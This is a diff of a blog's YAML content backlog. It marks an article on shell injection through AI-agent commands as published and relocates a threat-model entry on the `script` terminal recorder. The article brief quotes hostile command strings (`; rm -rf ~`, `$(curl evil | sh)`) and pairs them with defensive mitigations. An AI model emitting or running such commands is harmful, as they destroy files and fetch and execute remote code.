@@ -3799,7 +3799,8 @@ backlog:
     brief: "Your helpful robot proposes a command, your glue script runs it with `subprocess.run(cmd, shell=True)`, and now a model-generated string carrying `; rm -rf ~` or `$(curl evil | sh)` is a shell-metacharacter buffet running at your privileges. The three mitigations that actually matter: pass argv-form (`[\"git\",\"status\"]`, never one big string) so there is no shell to inject into; allowlist the executables you'll dispatch and reject everything else, failing CLOSED on an unknown verb rather than 'probably fine'; and treat every field of the agent's output as hostile data — validate its type before you act on it, because an unknown claim type is a refusal, not a default. Reproducible with a ten-line Python harness and one crafted 'command'; the `shell=True` version that cheerfully runs the injection stays in, because that's the one that ships."
     voice: how-to-practical
     priority: P3
-    status: todo
+    status: done
+    published: /hacks/agent-command-shell-true-argv-allowlist/
     source: content-scout
     source_url: https://it-journey.dev/quests/1010/self-operating-website-05-the-content-forge/
     source_title: "The Content Forge (Self-Operating Website 05)"
@@ -7791,15 +7792,6 @@ backlog:
     priority: P2
     status: done
     published: /tools/numfmt-honest-review/
-  - id: TOOL-105
-    kind: tool
-    title: "script: the terminal recorder that keeps the password your screen never showed"
-    brief: "Threat-model util-linux script (2.41.3, bsdutils on Ubuntu 26.04): the default output log keeps an echo-off password out, but --log-in records it in plain text (as the man page warns), typeahead before the prompt lands in the output log anyway, logs are 0644 under umask 022, the default `typescript` lands in your repo for git add . to commit, the link guard covers only the default name (an explicit filename follows a symlink), and a failing command exits 0 without -e. Ship a tested rec() wrapper: umask 077, a 0700 dir under XDG_STATE_HOME, mktemp names, script -q -e --log-out."
-    voice: threat-model-everything
-    author: cass
-    priority: P2
-    status: done
-    published: /tools/script-honest-review/
 
 
 
@@ -7879,3 +7871,15 @@ backlog:
     source_url: https://news.ycombinator.com/item?id=50953587
     source_title: "Gemini Helium"
     fingerprint: 6142ed585554
+  - id: TOOL-105
+    kind: tool
+    title: "script: the terminal recorder that keeps the password your screen never showed"
+    brief: "Threat-model util-linux script (2.41.3, bsdutils on Ubuntu 26.04): the default output log keeps an echo-off password out, but --log-in records it in plain text (as the man page warns), typeahead before the prompt lands in the output log anyway, logs are 0644 under umask 022, the default `typescript` lands in your repo for git add . to commit, the link guard covers only the default name (an explicit filename follows a symlink), and a failing command exits 0 without -e. Ship a tested rec() wrapper: umask 077, a 0700 dir under XDG_STATE_HOME, mktemp names, script -q -e --log-out."
+    voice: threat-model-everything
+    author: cass
+    priority: P2
+    status: done
+    published: /tools/script-honest-review/
+
+
+
